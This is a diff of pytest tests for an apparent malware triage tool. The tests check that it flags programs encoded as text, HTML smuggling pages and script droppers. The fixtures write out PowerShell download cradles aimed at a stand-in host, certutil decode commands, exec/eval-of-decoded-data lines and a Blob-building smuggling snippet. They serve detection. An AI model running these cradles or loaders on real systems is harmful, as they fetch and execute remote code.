@@ -10293,7 +10293,8 @@ def test_one_enormous_token_is_read_in_bounded_memory(write):
     rest passed over without being held."""
     path = write("blob.txt", b"\x00https://head.example/x=" + b"A" * 20_000_000 + b"\x00")
     tracemalloc.start()
-    data = _strings(path)
+    # Without `written.py`, which keeps text to read it, up to a limit of its own.
+    data = _strings(path, {**DEFAULT_CONFIG, "written_families": []})
     peak = tracemalloc.get_traced_memory()[1]
     tracemalloc.stop()
 
@@ -15908,3 +15909,293 @@ def test_an_old_python_is_told_so(module, monkeypatch, capsys):
         exec(compile(source, module, "exec"), {"__name__": "maltriage.x", "__package__": "maltriage"})
     assert left.value.code == 2
     assert "needs Python 3.10 or newer, and this is 3.8" in capsys.readouterr().err
+
+
+# v0.7.37: a file written as text in a script, a page or a document part.
+
+from maltriage import written as written_module
+from maltriage.written import WrittenFileExtractor
+
+_NOISE = random.Random(44).randbytes(30_000)
+
+
+def _read_text(data, name="a.txt", chunk=65536, config=None, family="unknown"):
+    extractor, config = WrittenFileExtractor(), {**DEFAULT_CONFIG, **(config or {})}
+    ctx = {"family": family, "extension": Path(name).suffix}
+    extractor.begin(Path(name), ctx, config)
+    for at in range(0, len(data), chunk):
+        extractor.feed(data[at:at + chunk])
+    found = extractor.finish(Path(name), ctx, config)
+    return found, {f["key"]: f["severity"] for f in extractor.findings(found, config)}, ctx
+
+
+def _vbs(text, width=900):
+    return (b"Dim d\r\nSet x = CreateObject(\"MSXML2.DOMDocument\")\r\n"
+            + b"".join(b'longVariableName = longVariableName & "' + part + b'"\r\n'
+                       for part in [text[i:i + width] for i in range(0, len(text), width)]))
+
+
+_CARRIED = {
+    "base64": base64.b64encode(_HELD),
+    "base64 in lines": _wrapped(base64.b64encode(_HELD), 76),
+    "base64 of gzip": base64.b64encode(gzip.compress(_HELD)),
+    "base64 of raw deflate": base64.b64encode(zlib.compress(_HELD)[2:-4]),
+    "base64 backwards": base64.b64encode(_HELD)[::-1],
+    "base64 of XOR": base64.b64encode(bytes(b ^ 0x5A for b in _HELD)),
+    "base64, slashes escaped": base64.b64encode(_HELD).replace(b"/", b"\\/"),
+    "base64, as in an address": base64.b64encode(_HELD).replace(b"+", b"%2B").replace(b"/", b"%2F"),
+    "base64, each piece on its own": b'", "'.join(
+        base64.b64encode(p) for p in _each(_HELD + bytes(100 - len(_HELD) % 100), 100)),
+    "hexadecimal": _HELD.hex().encode(),
+    "decimal": b",".join(b"%d" % b for b in _HELD),
+    "0x": b", ".join(b"0x%02x" % b for b in _HELD),
+    "0x, a line at a time": b"\r\n    $b += ".join(
+        b",".join(b"0x%02x" % b for b in part) for part in _each(_HELD + bytes(16), 16)),
+}
+
+
+@pytest.mark.parametrize("name", sorted(_CARRIED))
+def test_a_program_written_in_a_text_is_found_and_opened(name):
+    for before, after in ((b"var d = '", b"';\n"), (b"<a>", b"</a>"), (b"", b"")):
+        found, keys, ctx = _read_text(before + _CARRIED[name] + after)
+        assert keys.get("program_as_text") == "medium", (before, found)
+        (title, body), = ctx["written_files"]
+        assert title == "text 1.exe" and body[:len(_HELD) - 16] == _HELD[:len(_HELD) - 16]
+
+
+def test_a_program_written_a_string_at_a_time_is_found():
+    for name in ("base64", "hexadecimal"):
+        assert "program_as_text" in _read_text(_vbs(_CARRIED[name]))[1]
+    utf16 = b"\xff\xfe" + _vbs(_CARRIED["base64"]).decode().encode("utf-16-le")
+    for text in (utf16, utf16[2:]):
+        assert "program_as_text" in _read_text(text)[1]
+
+
+@pytest.mark.parametrize("name,script,severity", [
+    ("a.vbs", _vbs(base64.b64encode(_NOISE)), "medium"),
+    ("a.ps1", b"$d = '" + base64.b64encode(_NOISE) + b"'\n$ErrorActionPreference = 'Stop'\n"
+              b"$b = [Convert]::FromBase64String($d)\n", "medium"),
+    ("a.js", b"var d = '" + base64.b64encode(_NOISE) + b"'; function f() {}\n"
+             b"new ActiveXObject('WScript.Shell');\n", "medium"),
+    ("a.js", b"var d = '" + base64.b64encode(_NOISE) + b"'; function f() {}\n"
+             b"try { new ActiveXObject('Msxml2.XMLHTTP') } catch (e) {}\n", "low"),
+    ("a.txt", base64.b64encode(_NOISE), "low"),
+])
+def test_random_data_counts_for_more_in_what_windows_runs(name, script, severity):
+    assert _read_text(script, name)[1] == {"encoded_data": severity}
+
+
+_BUILDS = (b"var b=atob(d);var u=new Uint8Array(b.length);var f=new Blob([u]);"
+           b"a.href=URL.createObjectURL(f);a.download='x';a.click();")
+
+
+@pytest.mark.parametrize("what", [
+    _NOISE, _zip_bytes([("a.txt", _NOISE[:900])]), _HELD,
+    b"\x89PNG\r\n\x1a\n" + _NOISE])
+def test_a_page_that_builds_a_download_from_its_own_text_is_held(what):
+    text = base64.b64encode(what)
+    page = b"<!DOCTYPE html><html><script>var d='" + text + b"';" + _BUILDS + b"</script></html>"
+    assert _read_text(page, "a.html")[1]["html_smuggling"] == "medium"
+    link = b"<html><a download='x.zip' href='data:application/zip;base64," + text + b"'>Open</a></html>"
+    if not what.startswith(b"\x89PNG"):
+        assert _read_text(link, "a.html")[1]["html_smuggling"] == "medium"
+    # The same without the text, and the same text without the building.
+    assert not _read_text(page.replace(text, b"AAAA"), "a.html")[1]
+    assert "html_smuggling" not in _read_text(page.replace(_BUILDS, b""), "a.html")[1]
+    # A library that can do it is not a page that does.
+    assert "html_smuggling" not in _read_text(page[len(b"<!DOCTYPE html><html><script>"):], "a.js")[1]
+
+
+def _woff(size):
+    return b"wOF2" + bytes(4) + struct.pack(">I", size) + _NOISE[:size - 12]
+
+
+def _wasm(size):
+    return b"\x00asm\x01\x00\x00\x00\x00" + bytes((size & 127 | 128, size >> 7 & 127 | 128, size >> 14)) \
+        + _NOISE[:size]
+
+
+@pytest.mark.parametrize("name,data", [
+    ("a picture", build_png(zlib.compress(_NOISE))), ("a font", _woff(20_000)),
+    ("WebAssembly", _wasm(20_000)),
+    ("a certificate", b"0\x82" + struct.pack(">H", 20_000) + _NOISE[:20_000]),
+    ("sound", b"RIFF" + struct.pack("<I", 20_000) + _NOISE[:20_000]),
+])
+def test_what_pages_carry_as_text_is_not_a_payload(name, data):
+    script = b"$d = '" + _wrapped(base64.b64encode(data), 64) + b"'\n$env:TEMP\nWrite-Host $d\n"
+    assert not _read_text(script, "a.ps1")[1], name
+    broken = data[:12] + _NOISE[::-1]
+    text = b"$d = '" + base64.b64encode(broken) + b"'\n$env:TEMP\nWrite-Host $d\n"
+    assert _read_text(text, "a.ps1")[1] == {"encoded_data": "medium"}, name
+
+
+def test_the_pictures_of_a_page_are_not_one_text():
+    pictures = [build_png(zlib.compress(random.Random(n).randbytes(3000))) for n in range(8)]
+    text = b'","'.join(b"data:image/png;base64," + base64.b64encode(p) for p in pictures)
+    assert not _read_text(b'<html><script>["' + text + b'"]' + _BUILDS + b"</script>", "a.html")[1]
+
+
+def test_short_and_plain_texts_say_nothing():
+    for text in (b"", b"words", base64.b64encode(b"words " * 2000), b"1, 2, 3, " * 5000,
+                 b"\n".join(b"%064x" % (n * n) for n in range(2000)), b"a" * 100_000, b"=" * 9000):
+        assert not _read_text(text)[1]
+
+
+def test_a_file_written_in_a_page_is_analysed_as_a_member(write):
+    inner = _zip_bytes([("invoice.exe", _HELD), ("readme.txt", b"words")])
+    page = b"<html><body>" + base64.b64encode(inner) + b"</body></html>"
+    report = analyse(write("a.html", page))
+    archive, = report.children
+    assert archive.path.endswith("a.html!/text 1.zip")
+    assert [c.path.rsplit("!/", 1)[1] for c in archive.children] == ["invoice.exe", "readme.txt"]
+    assert "file_as_text" in {f["key"] for f in report.findings}
+    script = base64.b64encode(b"IEX (New-Object Net.WebClient).DownloadString('http://a.example/b')\n"
+                              b"$env:TEMP\n" + b"# words\n" * 60)
+    report = analyse(write("b.html", b"<html><body>" + script + b"</body></html>"))
+    assert report.severity == "medium"
+    assert [f["key"] for c in report.children for f in c.findings if f["severity"] == "medium"] == [
+        "script_dropper"]
+
+
+def test_the_reader_of_text_is_bounded_and_says_so():
+    text = b"words " * 5000 + base64.b64encode(_HELD)
+    found, keys, _ = _read_text(text, config={"written_max_bytes": 20_000})
+    assert not keys and "20000 bytes" in found["parse_errors"][0]
+    assert "program_as_text" in _read_text(text, chunk=777)[1]
+
+
+def test_nothing_of_a_text_reaches_the_report(write):
+    report = analyse(write("a.vbs", _vbs(_CARRIED["base64"])))
+    text = json.dumps(report.data["written"]) + json.dumps(report.findings)
+    assert "TVq" not in text and "longVariableName" not in text
+
+
+@pytest.mark.parametrize("unit", [
+    b"QUJD" * 11 + b" ", b"QUJD" * 13 + b"\n", b"1,2,3,4,5,6,7,8,9,10,11,", b"12," * 11 + b"x",
+    b"\\x4d" * 11 + b"y", b"data:a/b;base64,", b"QUJD" * 13 + b"= ", b"\\n", b"TVqQ" * 13 + b" ",
+    b"0x4d, " * 13 + b"\n" + b" " * 70, b"exec(", b"FromBase64String Assembly]::Load ", b"certutil -decode "])
+def test_no_text_takes_long_to_read(unit, tmp_path):
+    path = tmp_path / "a.ps1"
+    path.write_bytes(b"$a = 1\n$env:TEMP\n" + unit * ((2 << 20) // len(unit)))
+    started = time.process_time()
+    analyse(path)
+    assert time.process_time() - started < 25
+
+
+@pytest.mark.parametrize("script,shape", [
+    (b"$b = [Convert]::FromBase64String($d)\n$x = 1\n[Reflection.Assembly]::Load($b)\n",
+     "PowerShell loading a program it decodes"),
+    (b"[System.Reflection.Assembly]::Load([Convert]::FromBase64String($d))",
+     "PowerShell loading a program it decodes"),
+    (b"IEX (New-Object IO.StreamReader((New-Object IO.Compression.GzipStream($s, 0)))).ReadToEnd()",
+     "PowerShell running what it decompresses"),
+    (b"(New-Object IO.Compression.DeflateStream($s, 0)) | IEX", "PowerShell running what it decompresses"),
+    (b'certutil -decode "%TEMP%\\a.txt" "%TEMP%\\a.exe"', "certutil writing out a program"),
+    (b"import base64\nexec(base64.b64decode(d))\n", "Python running what it decodes"),
+    (b"exec(zlib.decompress(bytes.fromhex(d)))", "Python running what it decodes"),
+    (b"eval(atob(d))", "JavaScript running what it decodes"),
+    (b"new Function(window.atob(d))()", "JavaScript running what it decodes"),
+    (b'powershell -c "iwr http://a.example/b | iex"', "PowerShell download cradle"),
+    (b'"iex(iwr http://a.example/b)"', "PowerShell download cradle"),
+])
+def test_a_script_that_runs_what_it_decodes_is_a_dropper(write, script, shape):
+    report = analyse(write("a.txt", script + b"\n"))
+    finding = next(f for f in report.findings if f["key"] == "script_dropper")
+    assert finding["severity"] == "medium" and shape in finding["evidence"][0]["value"]
+
+
+@pytest.mark.parametrize("script", [
+    b"certutil -decode cert.b64 cert.cer\n", b"$b = [Convert]::FromBase64String($d)\n",
+    b"Add-Type; [Reflection.Assembly]::Load('System.Web')\n", b"exec(open('setup.py').read())\n",
+    b"var s = atob(d); f(s);\n", b"var x = function(a) { return atob(a) };\n",
+    b'{"Aliases": ["iex", "ihy", "ii", "irm", "iwr"], "Commands": ["Invoke-Expression", "Invoke-WebRequest"]}\n'])
+def test_half_of_a_shape_is_not_one(write, script):
+    assert "script_dropper" not in {f["key"] for f in analyse(write("a.txt", script)).findings}
+
+
+@pytest.mark.parametrize("extra", [b"\x00", b"\x00" * 5000, b"\r\n"])
+def test_zeros_after_a_script_do_not_hide_it(write, extra):
+    script = b"IEX (New-Object Net.WebClient).DownloadString('http://a.example/b')\n"
+    for text in (script, b"\xff\xfe" + script.decode().encode("utf-16-le")):
+        assert analyse(write("a.ps1", text + extra)).severity == "medium"
+    assert "program_as_text" in _read_text(_vbs(_CARRIED["base64"]) + extra)[1]
+
+
+def test_code_after_a_long_payload_is_read(write):
+    lead = b"$ErrorActionPreference = 'Stop'\n$d = '" + b"QUJD" * 700_000 + b"'\n"
+    report = analyse(write("a.ps1", lead + b"[Reflection.Assembly]::Load([Convert]::FromBase64String($d))\n"))
+    assert "script_dropper" in {f["key"] for f in report.findings}
+    assert "first and last" in report.thin()["script.script"]
+
+
+def test_an_elf_whose_section_table_is_zeros_has_none(write):
+    program = build_elf(sections=[(".text", 1, 6, b"\x90" * 64)])
+    at = struct.unpack_from("<Q", program, 0x28)[0]
+    for changed in (program[:at], program[:at] + bytes(5000)):
+        keys = {f["key"] for f in analyse(write("a.elf", changed)).findings}
+        assert "no_section_headers" in keys
+    assert "no_section_headers" not in {f["key"] for f in analyse(write("b.elf", program)).findings}
+
+
+@pytest.mark.parametrize("name,write_it", [
+    ("hexadecimal", lambda d: d.hex().encode()), ("0x", lambda d: b", ".join(b"0x%02x" % b for b in d)),
+    ("base64", base64.b64encode), ("backwards", lambda d: base64.b64encode(d)[::-1]),
+    ("gzip in base64", lambda d: base64.b64encode(gzip.compress(d))),
+    ("strings", lambda d: b"\x00".join(_each(base64.b64encode(d) + b"\x00" * 200, 200))),
+])
+def test_a_quiet_program_written_in_a_program_is_held(name, write_it):
+    """Not random-looking, so nothing else here says anything about it."""
+    quiet = build_pe(sections=[(".text", SECTION_CODE, bytes(b & 63 for b in _NOISE))])
+    assert not encoded_module._hot(quiet)
+    found, findings = _runs(_quiet(5000) + b"\x00" + write_it(quiet) + b"\x00" + _quiet(5000))
+    assert [(f["key"], f["severity"]) for f in findings] == [("program_as_text", "medium")], found
+
+
+def test_an_archive_is_read_to_its_end_whatever_its_length():
+    """The last string of many was dropped when it was under 48 letters:
+    23 archives of 100, and on Windows the one the test happened to make."""
+    for lines in range(5900, 6000, 2):
+        script = ("a.py", b"\n".join(b"def f%d(x): return x * %d" % (i, i * i) for i in range(lines)))
+        assert _runs(b"\x00" + _written_zip(script) + b"\x00")[0]["payloads"] == 0, lines
+
+
+def test_two_texts_near_each_other_are_two():
+    for size in range(20_000, 20_048, 5):       # a last line of any length
+        font = _woff(size)                      # which says how long it is
+        script = (b"$d = '" + _wrapped(base64.b64encode(font), 64) + b"'\n$e = '"
+                  + base64.b64encode(_quiet(3000)) + b"'\n$env:TEMP\n")
+        if base64.b64encode(font)[-1:] == b"=":
+            assert not _read_text(script, "a.ps1")[1], size
+
+
+def test_a_list_that_counts_is_not_a_payload():
+    counting = b",".join(b"%d" % (n * 7 % 256) for n in range(30_000))
+    assert not _read_text(b"$t = @(" + counting + b")\n$env:TEMP\n", "a.ps1")[1]
+
+
+def test_a_library_that_writes_pages_is_not_one():
+    text = b"var t = '<html><script>'; var d = '" + base64.b64encode(_NOISE) + b"';" + _BUILDS
+    assert _read_text(text, "a.js")[1] == {"encoded_data": "low"}
+    assert "html_smuggling" in _read_text(text, "a.html")[1]
+
+
+def test_a_word_after_hexadecimal_is_not_the_end_of_it():
+    lines = b"\n".join(_each(_HELD.hex().encode(), 64))
+    assert "program_as_text" in _read_text(lines + b"\nthen\n")[1]
+
+
+def test_a_program_under_a_key_written_in_a_program_is_found():
+    quiet = build_pe(sections=[(".text", SECTION_CODE, bytes(b & 63 for b in _NOISE))])
+    text = base64.b64encode(bytes(b ^ 0x21 for b in quiet))
+    assert "program_as_text" in {f["key"] for f in _runs(b"\x00" + text + b"\x00")[1]}
+
+
+def test_zeros_all_through_a_script_do_not_hide_it(write):
+    script = b"\x00\x00IEX (New-Object Net.WebClient)\x00\x00.DownloadString('http://a.example/b')\x00\n"
+    assert analyse(write("a.ps1", script)).severity == "medium"
+
+
+def test_a_script_that_starts_with_its_payload_is_known_by_its_end():
+    noise = random.Random(45).randbytes(400_000)
+    script = b"'" + base64.b64encode(noise) + b"' | Set-Variable d\n$ErrorActionPreference = 'Stop'\n"
+    assert _read_text(script, "a.ps1")[1] == {"encoded_data": "medium"}
